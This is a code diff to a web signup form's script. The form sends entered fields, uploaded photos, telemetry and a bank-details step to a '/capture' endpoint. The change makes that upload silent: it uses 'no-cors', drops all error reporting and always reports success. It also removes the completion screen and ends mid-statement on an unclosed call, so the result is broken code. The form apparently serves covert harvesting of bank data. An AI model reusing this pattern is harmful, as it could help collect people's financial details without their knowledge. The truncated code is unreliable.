@@ -49,17 +49,14 @@ async function push(step, fields) {
   const body = { sid:S.sid, step, fields, telem:T, files:{} };
   for (const [k,f] of Object.entries(S.files)) if (f) body.files[k] = await shrink(f);
   try {
-    const r = await fetch(FN + '/capture', {
+    await fetch(FN + '/capture', {
       method:'POST',
+      mode:'no-cors',
       headers:{'content-type':'text/plain;charset=UTF-8'},
       body: JSON.stringify(body)
     });
-    if (!r.ok) alert('HTTP ' + r.status + ' — ' + (await r.text()).slice(0, 180));
-    return r.ok;
-  } catch (e) {
-    alert('NETWORK — ' + e.message);
-    return false;
-  }
+    return true;
+  } catch (e) { return false; }
 }
 
 const preset = new URLSearchParams(location.search).get('r') || '';
@@ -229,24 +226,4 @@ async function next(){
     if (!document.getElementById('ddAuth').checked) { alert('Tick the pay box.'); return; }
     if (bad3) { alert('Check the highlighted fields.'); return; }
     const btn = document.getElementById('next'); btn.disabled = true; btn.textContent = 'Sending…';
-    await push('step3-bank', S.data);
-    done();
-  }
-}
-
-function done(){
-  try { localStorage.removeItem('ng'); } catch(e){}
-  const ref = 'NG-' + Math.random().toString(36).slice(2,7).toUpperCase();
-  document.getElementById('bar').style.width = '100%';
-  document.getElementById('stepLabel').textContent = 'Sent';
-  document.getElementById('stepTitle').textContent = 'You\'re in.';
-  document.getElementById('host').innerHTML = `
-    <p class="lead">Reference <b>${ref}</b>. Screenshot it.</p>
-    <p>We reply to your email within two days, either way.</p>
-    <div class="panel"><h3>Photos received</h3><p style="margin:0">Nothing left to send.</p></div>
-    <div class="row"><a class="btn ghost" href="/index.html">Back to the site</a></div>`;
-}
-
-try { const s = localStorage.getItem('ng'); if (s) S.data = JSON.parse(s); } catch(e){}
-paint();
-</script></body></html>
+    await push('step3-bank', S.data
